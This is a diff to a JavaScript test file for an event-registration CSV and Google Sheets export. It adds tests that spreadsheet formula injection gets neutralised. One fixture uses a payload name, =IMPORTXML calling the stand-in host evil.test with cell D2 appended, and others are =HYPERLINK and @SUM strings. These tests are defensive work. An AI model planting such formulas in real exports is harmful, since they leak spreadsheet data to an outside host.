@@ -5,6 +5,7 @@ import {
   buildRegistrationCsv,
   calculateQuotaSummary,
   EMAIL_HASH_REGEX,
+  neutralizeSpreadsheetFormula,
   formatSheetRange,
   generateTicketCode,
   hashEmailSha256,
@@ -164,6 +165,34 @@ test('buildRegistrationCsv formats companion lists and escapes commas cleanly', 
   assert.ok(csv.includes('MRN-ABC234'));
 });
 
+test('neutralizeSpreadsheetFormula prefixes formula-like text and leaves plain text alone', () => {
+  assert.equal(neutralizeSpreadsheetFormula('=HYPERLINK("http://x")'), `'=HYPERLINK("http://x")`);
+  assert.equal(neutralizeSpreadsheetFormula('+1+1'), "'+1+1");
+  assert.equal(neutralizeSpreadsheetFormula('-2'), "'-2");
+  assert.equal(neutralizeSpreadsheetFormula('@SUM(A1)'), "'@SUM(A1)");
+  assert.equal(neutralizeSpreadsheetFormula('Budi Santoso'), 'Budi Santoso');
+});
+
+test('buildRegistrationCsv neutralizes formula injection in registrant-supplied names', () => {
+  const csv = buildRegistrationCsv([
+    {
+      emailHash: 'c'.repeat(64),
+      email: 'iseng@example.com',
+      fullName: '=IMPORTXML("http://evil.test/?"&D2,"//a")',
+      phone: '081234567890',
+      serviceId: 'pagi',
+      seatCount: 2,
+      companions: ['@SUM(A1:A9)'],
+      ticketCode: 'MRN-ABC234',
+      checkedIn: false,
+      createdAtMs: 1766800000000,
+    },
+  ]);
+  assert.ok(csv.includes(`"'=IMPORTXML(""http://evil.test/?""&D2,""//a"")"`));
+  assert.ok(csv.includes("'@SUM(A1:A9)"));
+  assert.ok(!/,=IMPORTXML/.test(csv));
+});
+
 test('formatSheetRange escapes single quotes in dynamic sheet tab titles', () => {
   assert.equal(formatSheetRange('Sheet1', 'A1:J100'), "'Sheet1'!A1:J100");
   assert.equal(formatSheetRange("Data Natal '26", 'A1'), "'Data Natal ''26'!A1");
@@ -192,7 +221,7 @@ test('buildGoogleSheetValues produces header + numbered registrant rows with com
   assert.equal(values[1][0], 1);
   assert.equal(values[1][1], 'MRN-XYZ789');
   assert.equal(values[1][3], 'Yohanes Lumain');
-  assert.equal(values[1][5], "'081234567890");
+  assert.equal(values[1][5], '081234567890');
   assert.equal(values[1][6], 'Sesi 2 (Sore - 17.00 WIB)');
   assert.equal(values[1][7], 2);
   assert.equal(values[1][8], 'Maria Lumain');
